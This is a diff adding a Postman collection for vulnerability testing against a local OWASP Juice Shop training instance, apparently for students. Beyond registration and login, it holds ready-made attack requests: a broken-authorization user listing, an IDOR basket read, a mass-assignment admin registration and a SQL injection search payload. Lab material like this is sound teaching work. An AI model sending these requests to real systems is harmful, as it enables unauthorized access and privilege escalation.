@@ -1,0 +1,142 @@
+{
+  "info": {
+    "name": "OWASP Juice Shop - Vulnerability Testing",
+    "description": "Collection for testing API vulnerabilities in Juice Shop",
+    "schema": "https://schema.getpostman.com/json/collection/v2.1.0/collection.json"
+  },
+  "item": [
+    {
+      "name": "1. User Registration",
+      "request": {
+        "method": "POST",
+        "header": [
+          {
+            "key": "Content-Type",
+            "value": "application/json"
+          }
+        ],
+        "body": {
+          "mode": "raw",
+          "raw": "{\n  \"email\": \"student@example.com\",\n  \"password\": \"Student123!\",\n  \"passwordRepeat\": \"Student123!\",\n  \"securityQuestion\": {\n    \"id\": 1,\n    \"answer\": \"cat\"\n  }\n}"
+        },
+        "url": {
+          "raw": "http://localhost:3000/api/Users",
+          "protocol": "http",
+          "host": ["localhost"],
+          "port": "3000",
+          "path": ["api", "Users"]
+        }
+      }
+    },
+    {
+      "name": "2. User Login",
+      "request": {
+        "method": "POST",
+        "header": [
+          {
+            "key": "Content-Type",
+            "value": "application/json"
+          }
+        ],
+        "body": {
+          "mode": "raw",
+          "raw": "{\n  \"email\": \"student@example.com\",\n  \"password\": \"Student123!\"\n}"
+        },
+        "url": {
+          "raw": "http://localhost:3000/rest/user/login",
+          "protocol": "http",
+          "host": ["localhost"],
+          "port": "3000",
+          "path": ["rest", "user", "login"]
+        }
+      }
+    },
+    {
+      "name": "3. Broken AuthZ - Get All Users",
+      "request": {
+        "method": "GET",
+        "header": [
+          {
+            "key": "Authorization",
+            "value": "Bearer {{jwt_token}}",
+            "description": "JWT token from login"
+          }
+        ],
+        "url": {
+          "raw": "http://localhost:3000/api/Users",
+          "protocol": "http",
+          "host": ["localhost"],
+          "port": "3000",
+          "path": ["api", "Users"]
+        }
+      }
+    },
+    {
+      "name": "4. IDOR - Access Other User Basket",
+      "request": {
+        "method": "GET",
+        "header": [
+          {
+            "key": "Authorization",
+            "value": "Bearer {{jwt_token}}"
+          }
+        ],
+        "url": {
+          "raw": "http://localhost:3000/rest/basket/7",
+          "protocol": "http",
+          "host": ["localhost"],
+          "port": "3000",
+          "path": ["rest", "basket", "7"]
+        }
+      }
+    },
+    {
+      "name": "5. Mass Assignment - Admin Registration",
+      "request": {
+        "method": "POST",
+        "header": [
+          {
+            "key": "Content-Type",
+            "value": "application/json"
+          }
+        ],
+        "body": {
+          "mode": "raw",
+          "raw": "{\n  \"email\": \"hacker@example.com\",\n  \"password\": \"Hacker123!\",\n  \"passwordRepeat\": \"Hacker123!\",\n  \"securityQuestion\": {\n    \"id\": 1,\n    \"answer\": \"test\"\n  },\n  \"role\": \"admin\"\n}"
+        },
+        "url": {
+          "raw": "http://localhost:3000/api/Users",
+          "protocol": "http",
+          "host": ["localhost"],
+          "port": "3000",
+          "path": ["api", "Users"]
+        }
+      }
+    },
+    {
+      "name": "6. SQL Injection - Products Search",
+      "request": {
+        "method": "GET",
+        "url": {
+          "raw": "http://localhost:3000/rest/products/search?q='))--",
+          "protocol": "http",
+          "host": ["localhost"],
+          "port": "3000",
+          "path": ["rest", "products", "search"],
+          "query": [
+            {
+              "key": "q",
+              "value": "'))--"
+            }
+          ]
+        }
+      }
+    }
+  ],
+  "variable": [
+    {
+      "key": "jwt_token",
+      "value": "your_jwt_token_here"
+    }
+  ]
+}
